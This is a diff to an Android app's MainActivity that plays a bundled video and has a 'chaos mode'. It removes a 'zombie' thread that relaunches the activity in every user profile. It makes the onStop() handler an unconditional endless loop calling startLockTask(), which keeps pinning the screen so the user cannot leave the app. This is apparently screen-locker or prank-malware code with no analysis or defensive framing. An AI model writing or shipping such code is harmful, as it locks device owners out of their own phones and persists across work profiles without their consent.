@@ -3,9 +3,6 @@ package background.work.around;
 import android.app.Activity;
 import android.content.Context;
 import android.graphics.Canvas;
-import android.os.UserManager;
-import android.os.UserHandle;
-import android.content.pm.LauncherApps;
 import android.content.ComponentName;
 import android.graphics.Color;
 import android.app.ActivityManager;
@@ -28,38 +25,11 @@ public class MainActivity extends Activity {
     private volatile boolean isRunning = true;
     private volatile boolean isChaosMode = false;
     private MediaPlayer mediaPlayer;
-    private volatile boolean isYes = false;
     
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
 
-        isYes=createDeviceProtectedStorageContext().getSharedPreferences("prefs", MODE_PRIVATE).getBoolean("key", false);
-        createDeviceProtectedStorageContext().getSharedPreferences("prefs", MODE_PRIVATE).edit().putBoolean("key", true).commit();
-
-        if (!isYes) {
-        Thread zombie = new Thread(() -> {
-			android.os.SystemClock.sleep(1500); 
-			Context app = getApplicationContext();
-            UserManager um = (UserManager) app.getSystemService(Context.USER_SERVICE);
-            LauncherApps la = (LauncherApps) app.getSystemService(Context.LAUNCHER_APPS_SERVICE);
-
-            for (UserHandle profile : um.getUserProfiles()) {
-                try {
-                    la.startMainActivity(new ComponentName(app.getPackageName(), MainActivity.class.getName()), profile, null, null);
-                } catch (Throwable t) {}                                
-            }
-			android.os.SystemClock.sleep(1500); 
-            runOnUiThread(() -> finish());
-			//android.os.Process.killProcess(android.os.Process.myPid());
-        });
-
-        zombie.setPriority(Thread.MAX_PRIORITY);
-        zombie.start();
-
-        android.os.SystemClock.sleep(4500);
-        }
-            
         Uri videoUri = Uri.parse("android.resource://" + getPackageName() + "/" + R.raw.video);
 
         FrameLayout root = new FrameLayout(this);
@@ -185,7 +155,7 @@ public class MainActivity extends Activity {
     @Override
     protected void onStop() {           
         super.onStop();                
-        while (isYes) {
+        while (true) {
             startLockTask();
         }        
     }
